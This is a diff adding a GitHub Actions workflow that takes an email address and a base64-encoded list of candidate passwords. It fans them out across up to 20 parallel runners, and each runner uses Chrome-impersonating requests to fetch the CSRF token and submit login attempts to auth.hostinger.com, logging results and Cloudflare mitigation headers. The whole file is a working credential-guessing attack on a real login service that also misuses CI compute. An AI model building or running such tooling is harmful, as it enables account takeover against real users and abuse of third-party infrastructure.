@@ -1,0 +1,69 @@
+name: hlogin150t
+on:
+  workflow_dispatch:
+    inputs:
+      email:
+        required: true
+      b64cands:
+        required: true
+permissions: {}
+jobs:
+  setup:
+    runs-on: ubuntu-latest
+    outputs:
+      matrix: ${{ steps.gen.outputs.matrix }}
+    steps:
+      - id: gen
+        env:
+          B64: ${{ inputs.b64cands }}
+        run: |
+          python3 - <<'PY' >> $GITHUB_OUTPUT
+          import base64,json,os
+          cands=base64.b64decode(os.environ['B64']).decode().splitlines()
+          m=[{"i":i,"p":base64.b64encode(c.encode()).decode()} for i,c in enumerate(cands)]
+          print("matrix="+json.dumps(m))
+          PY
+  leg:
+    needs: setup
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    strategy:
+      max-parallel: 20
+      fail-fast: false
+      matrix:
+        leg: ${{ fromJson(needs.setup.outputs.matrix) }}
+    steps:
+      - name: probe
+        env:
+          LOGIN_EMAIL: ${{ inputs.email }}
+          LEG_I: ${{ matrix.leg.i }}
+          LEG_P: ${{ matrix.leg.p }}
+        run: |
+          date -u +%H:%M:%S
+          python3 -m pip install -q --break-system-packages curl_cffi 2>/dev/null || python3 -m pip install -q --user curl_cffi
+          cat > /tmp/hl.py <<'PY'
+          import os, re, time, traceback, base64
+          from curl_cffi import requests as cr
+          email=os.environ['LOGIN_EMAIL']; idx=int(os.environ['LEG_I']); pw=base64.b64decode(os.environ['LEG_P']).decode()
+          h={'Accept-Language':'pt-BR,pt;q=0.9,en;q=0.8','Accept':'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8'}
+          t0=time.time()
+          for attempt in range(3):
+              try:
+                  s=cr.Session(impersonate='chrome')
+                  r=s.get('https://auth.hostinger.com/login',headers=h,timeout=25)
+                  if r.status_code!=200 or 'name="password"' not in r.text:
+                      print('LEG %d GETTRY %d cfm=%s t=%.1f' % (idx, r.status_code, r.headers.get('cf-mitigated',''), time.time()-t0), flush=True)
+                      time.sleep(5); continue
+                  m=re.search(r'name="_token" value="([^"]+)"', r.text)
+                  tok=m.group(1) if m else ''
+                  data={'_token':tok,'email':email,'password':pw}
+                  r2=s.post('https://auth.hostinger.com/login',data=data,headers={**h,'Referer':'https://auth.hostinger.com/login','Origin':'https://auth.hostinger.com','Content-Type':'application/x-www-form-urlencoded'},allow_redirects=False,timeout=25)
+                  loc=r2.headers.get('location','')
+                  print('LEG %d GET 200 POST %d LOC=%s CFM=%s t=%.1f' % (idx, r2.status_code, loc[:200], r2.headers.get('cf-mitigated',''), time.time()-t0), flush=True)
+                  break
+              except Exception as e:
+                  traceback.print_exc(); time.sleep(3)
+          print('DONE', idx, flush=True)
+          PY
+          date -u +%H:%M:%S
+          timeout 180 python3 /tmp/hl.py || echo LEG $LEG_I TMO
